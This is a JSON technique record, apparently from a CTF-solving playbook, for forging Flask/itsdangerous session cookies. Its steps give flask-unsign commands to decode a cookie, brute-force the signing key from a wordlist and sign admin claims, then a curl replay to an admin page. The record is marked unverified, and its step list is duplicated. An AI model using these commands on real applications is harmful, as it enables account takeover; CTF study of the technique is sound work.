@@ -1,0 +1,391 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "flask-unsign",
+    "itsdangerous",
+    "flask session forgery"
+  ],
+  "related_techniques": [
+    "cookie-tampering-privilege",
+    "jwt"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Decoded session claims",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Recovered signing key and forged cookie",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Privileged response",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Cookie decoded",
+      "Key recovered",
+      "Forged cookie accepted",
+      "Privileged content or flag"
+    ],
+    "artifacts": [
+      "cookie values",
+      "forged response"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Forged cookie is rejected",
+      "likely_cause": "Wrong key or server-side session store",
+      "alternative": "Recheck the leak; try key rotation candidates",
+      "next_technique": "session-fixation"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 15,
+    "max_minutes": 45,
+    "notes": "Key discovery is the main variable."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-itsdangerous-session-forgery",
+  "technique_id": "TECH-4271ED0FBC2BE95B",
+  "name": "Flask/itsdangerous session forgery with a leaked key",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "session",
+  "platform": "Flask signed session cookies",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Flask",
+    "itsdangerous",
+    "Werkzeug",
+    "cookies"
+  ],
+  "description": "Flask signs session cookies with itsdangerous.URLSafeTimedSerializer over a TaggedJSONSerializer payload. If the SECRET_KEY leaks (source, config, debug page, SSTI), the cookie can be decoded, edited, and re-signed to impersonate an admin.",
+  "concept": "The cookie is integrity-protected, not encrypted; the key is the only barrier. A leaked key turns the session into editable client-side state.",
+  "objective": "Forge a valid Flask session cookie with privileged claims.",
+  "prerequisites": [],
+  "indicators": [
+    "`session=` cookie with `eyJ...` base64 payload",
+    "Flask/Werkzeug stack",
+    "SECRET_KEY in source, env, or debug output",
+    "No server-side session store"
+  ],
+  "flag_method": {
+    "method": "Read the flag from the admin page unlocked by the forged session.",
+    "location": "Admin/protected endpoint.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "Flask cookies are signed, not encrypted; claims are readable.",
+    "A leaked SECRET_KEY is equivalent to session forgery.",
+    "TaggedJSONSerializer wraps non-JSON types; preserve the structure when editing."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from 2025-2026 CTF write-ups in the local corpus; not independently executed.",
+    "evidence": "Corpus prevalence and mechanics extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T12:12:46.839708+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from 2025-2026 CTF write-ups in the local corpus; not independently executed. Corpus prevalence and mechanics extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "Flask session cookie",
+      "leaked SECRET_KEY",
+      "SSTI/debug config leak"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "decode",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Decode the session cookie",
+      "action": "Read the claims without a key to learn the session shape.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "flask-unsign --decode --cookie '{session_cookie}'",
+      "commands": [
+        {
+          "shell": "flask-unsign --decode --cookie '{session_cookie}'",
+          "description": "",
+          "expected": "JSON claims such as loggedin, username, or role."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "JSON claims such as loggedin, username, or role.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Base64-decode the first segment manually and parse the JSON.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "key",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Recover the signing key",
+      "action": "Look for SECRET_KEY in source, environment, debug output, or a template leak; confirm by re-signing.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "flask-unsign --unsign --cookie '{session_cookie}' --wordlist {wordlist}",
+      "commands": [
+        {
+          "shell": "flask-unsign --unsign --cookie '{session_cookie}' --wordlist {wordlist}",
+          "description": "",
+          "expected": "The key is recovered or confirmed from the leak."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The key is recovered or confirmed from the leak.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check config.py, .env, docker-compose, debug tracebacks, and SSTI output.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "forge",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Forge a privileged cookie",
+      "action": "Edit the claims and sign them with the recovered key.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "flask-unsign --sign --cookie \"{'loggedin': True, 'username': 'admin'}\" --secret '{secret_key}'",
+      "commands": [
+        {
+          "shell": "flask-unsign --sign --cookie \"{'loggedin': True, 'username': 'admin'}\" --secret '{secret_key}'",
+          "description": "",
+          "expected": "A valid signed cookie with the modified claims."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A valid signed cookie with the modified claims.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use itsdangerous directly if flask-unsign is unavailable (see code).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "replay",
+      "order": 4,
+      "phase": "verification",
+      "title": "Replay and access the privileged page",
+      "action": "Send the forged cookie and confirm the admin view or flag.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -H 'Cookie: session={forged_cookie}' 'http://{target}/admin'",
+      "commands": [
+        {
+          "shell": "curl -s -H 'Cookie: session={forged_cookie}' 'http://{target}/admin'",
+          "description": "",
+          "expected": "Admin content or the flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Admin content or the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Match the cookie name and path exactly; check secure/httponly flags.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "decode",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Decode the session cookie",
+      "action": "Read the claims without a key to learn the session shape.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "flask-unsign --decode --cookie '{session_cookie}'",
+      "commands": [
+        {
+          "shell": "flask-unsign --decode --cookie '{session_cookie}'",
+          "description": "",
+          "expected": "JSON claims such as loggedin, username, or role."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "JSON claims such as loggedin, username, or role.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Base64-decode the first segment manually and parse the JSON.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "key",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Recover the signing key",
+      "action": "Look for SECRET_KEY in source, environment, debug output, or a template leak; confirm by re-signing.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "flask-unsign --unsign --cookie '{session_cookie}' --wordlist {wordlist}",
+      "commands": [
+        {
+          "shell": "flask-unsign --unsign --cookie '{session_cookie}' --wordlist {wordlist}",
+          "description": "",
+          "expected": "The key is recovered or confirmed from the leak."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The key is recovered or confirmed from the leak.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check config.py, .env, docker-compose, debug tracebacks, and SSTI output.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "forge",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Forge a privileged cookie",
+      "action": "Edit the claims and sign them with the recovered key.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "flask-unsign --sign --cookie \"{'loggedin': True, 'username': 'admin'}\" --secret '{secret_key}'",
+      "commands": [
+        {
+          "shell": "flask-unsign --sign --cookie \"{'loggedin': True, 'username': 'admin'}\" --secret '{secret_key}'",
+          "description": "",
+          "expected": "A valid signed cookie with the modified claims."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A valid signed cookie with the modified claims.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use itsdangerous directly if flask-unsign is unavailable (see code).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "replay",
+      "order": 4,
+      "phase": "verification",
+      "title": "Replay and access the privileged page",
+      "action": "Send the forged cookie and confirm the admin view or flag.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -H 'Cookie: session={forged_cookie}' 'http://{target}/admin'",
+      "commands": [
+        {
+          "shell": "curl -s -H 'Cookie: session={forged_cookie}' 'http://{target}/admin'",
+          "description": "",
+          "expected": "Admin content or the flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Admin content or the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Match the cookie name and path exactly; check secure/httponly flags.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "flask-unsign",
+    "python3",
+    "curl"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T12:12:46.840301+00:00",
+  "updated_at": "2026-12-02T12:12:46.840308+00:00"
+}
